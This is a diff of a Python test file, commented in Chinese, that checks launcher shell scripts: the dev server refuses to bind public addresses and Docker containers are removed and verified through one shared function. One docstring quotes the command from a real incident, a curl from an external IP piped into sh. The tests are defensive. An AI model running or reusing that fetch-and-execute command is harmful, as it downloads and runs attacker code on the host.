@@ -94,6 +94,30 @@ def test_start_script_has_both_launch_modes():
     assert "FRONTEND_STATIC_SERVER=preview" in script, "缺 preview 这一显式临时选项的指引"
 
 
+def test_dev_mode_public_bind_is_refused_not_just_warned():
+    """dev 模式绑非回环地址必须**拒绝启动**，不能只打一条告警。
+
+    真实事故（2026-12-01）：线上 dev server（:5173）在网络可达，被利用执行
+    `/bin/sh -c "curl http%3A/185.190.56.193/vite1201.js | sh"`。告警文案早就写在
+    这里，但“告警后继续起”等于把 RCE 面保留下来——所以口径必须是 fail-loud。
+    """
+    script = START_ALL.read_text(encoding="utf-8")
+    m = re.search(
+        r'if \[ "\$FRONTEND_HOST" != "127\.0\.0\.1" \] && \[ "\$FRONTEND_HOST" != "localhost" \]; then'
+        r'[\s\S]{0,700}?return 1',
+        script,
+    )
+    assert m, "dev 绑定非回环地址仍只是告警：线上就是在这条路径上被打穿"
+    guard = m.group(0)
+    assert "ADH_ALLOW_DEV_EXPOSURE" in guard, \
+        "拒绝后无显式放行开关：本机联调会彻底没有出路（只能改脚本，等于没有护栏）"
+    assert "FRONTEND_MODE=static" in guard, "拒绝文案未给出服务器部署的正确形态"
+
+    env = ENV_EXAMPLE.read_text(encoding="utf-8")
+    assert "ADH_ALLOW_DEV_EXPOSURE" in env, \
+        ".env.example 未说明该逃生开关，后人只会删掉护栏"
+
+
 def test_static_nginx_config_contract():
     """生成的 nginx 配置必须覆盖 API 反代 / SPA 回退 / index.html 不缓存。"""
     script = START_ALL.read_text(encoding="utf-8")
@@ -156,9 +180,9 @@ def test_start_script_docker_branch_contracts():
         "未挂载派生配置；:z 缺失时 CentOS SELinux 会 403"
     assert 'docker image inspect "$FRONTEND_DOCKER_IMAGE"' in script, \
         "未在起容器前校验镜像（缺失必须显式失败，不自动 pull 也不静默换实现）"
-    # 探活失败必须回滚，不能留下 running 但 502 的容器
-    assert re.search(r"探活失败[^\n]*\n(?:[^\n]*\n){0,3}\s*docker rm -f", script), \
-        "docker 探活失败后未删除容器（留半态）"
+    # 探活失败必须回滚，不能留下 running 但 502 的容器；回滚同样按统一收口（删后核验）
+    assert re.search(r"探活失败[^\n]*\n(?:[^\n]*\n){0,4}\s*if ! remove_frontend_container", script), \
+        "docker 探活失败后未删除容器（留半态）或自己拼了 docker rm"
     # 容器是常驻服务：前台模式必须显式拒绝并指路后台模式
     assert "常驻容器，不支持前台模式" in script
 
@@ -181,14 +205,59 @@ def test_docker_conf_is_derived_from_single_source():
         "index.html 未禁缓存：发版后浏览器拿旧清单白屏"
 
 
-def test_stop_and_kill_close_docker_container_by_name():
-    """容器带 --restart，杀主进程会被拉起：必须按名 rm -f，且不各写一份名字。"""
-    for path in (STOP_ALL, KILL_PORTS):
+def test_container_name_and_removal_are_single_sourced():
+    """容器名只在 frontend_port.sh 解析；删除动作（含删后核验）也只在那里，stop/kill/start 复用。"""
+    for path in (STOP_ALL, KILL_PORTS, START_ALL):
         text = path.read_text(encoding="utf-8")
-        assert 'docker rm -f "$FRONTEND_DOCKER_CONTAINER"' in text, \
-            f"{path.name} 未按容器名收口（只 kill 进程会被 docker 重启）"
         assert "adh-frontend" not in text, \
             f"{path.name} 又写死了一份容器名：口径只允许在 frontend_port.sh 解析"
+        # 允许告警文案里写 `docker rm -f <name>`，但不得真的在本脚本拼删除命令
+        assert not re.search(r'docker rm -f\s+"?\$', text), \
+            f"{path.name} 自己拼了 docker rm：删除+核验应在 frontend_port.sh 一处（否则会再次出现静默跳过）"
+        assert "remove_frontend_container" in text, \
+            f"{path.name} 未复用统一的容器收口函数"
+
+    port_sh = FRONTEND_PORT_SH.read_text(encoding="utf-8")
+    assert 'docker rm -f "$t"' in port_sh, "删除动作未落在唯一口径文件"
+
+
+def test_container_shutdown_discovers_by_port_and_fails_loud():
+    """容器名对不上也必须收口，且删不掉时不得打印“已停止”（假成功）。
+
+    历史缺陷：stop/kill 只用 `docker container inspect $FRONTEND_DOCKER_CONTAINER`，
+    手工 docker run 起的别的名字或 compose 的 `<项目>-frontend-1` 一律 inspect 不到 →
+    静默跳过 → 随后按端口 kill 主进程 → --restart 把容器拉回来 → 脚本说“已停止”而服务还在。
+    """
+    port_sh = FRONTEND_PORT_SH.read_text(encoding="utf-8")
+    assert "find_container_by_listening_port()" in port_sh, \
+        "缺按监听端口反查容器的函数（host 网络容器在 docker ps 里看不到端口）"
+    assert "remove_frontend_container()" in port_sh, "缺统一的容器收口函数"
+    assert "/proc/$pid/cgroup" in port_sh, \
+        "未按 cgroup 归属识别容器进程（host 网络/端口映射两种形式只能靠这个）"
+    assert "docker container inspect \"$t\"" in port_sh, \
+        "删除后未核验容器真的不在了"
+
+    stop = STOP_ALL.read_text(encoding="utf-8")
+    assert "remove_frontend_container \"$FRONTEND_PORT\"" in stop, \
+        "stop-all 未复用统一收口（名字对不上就会静默放过）"
+    assert "docker_failed" in stop and "未真正停止" in stop, \
+        "stop-all 未把容器删除失败传递到结论（删不掉仍会报“已停止”）"
+    assert "find_container_by_listening_port" in stop, \
+        "stop-all 未校验端口/容器归属：kill 后不核验就会把“被 --restart 拉起”误报成已停止"
+    assert "部分服务未能停止" in stop and "exit 1" in stop, \
+        "停不掉时未非零退出（调用方会当成成功）"
+
+    kill = KILL_PORTS.read_text(encoding="utf-8")
+    assert 'remove_frontend_container "$FRONTEND_PORT"' in kill, \
+        "kill-ports 未复用统一收口"
+    assert "前端容器未能删除" in kill, "kill-ports 删除失败未显式报错"
+
+    start = START_ALL.read_text(encoding="utf-8")
+    assert 'remove_frontend_container "$FRONTEND_PORT"' in start, \
+        "start-all 起容器前未按端口收口残留（手工起的旧容器会继续占端口）"
+    # 启动/停止两侧的收尾都只能转调唯一口径：自己写一份 remove 就会再出现“名字对不上就跳过”
+    assert re.search(r"cleanup_frontend_docker\(\) \{\s*\n\s*remove_frontend_container \"\$FRONTEND_PORT\"", start), \
+        "start-all 的 cleanup_frontend_docker 未转调统一收口"
 
 
 def test_proxy_proto_is_forwarded_not_rewritten():
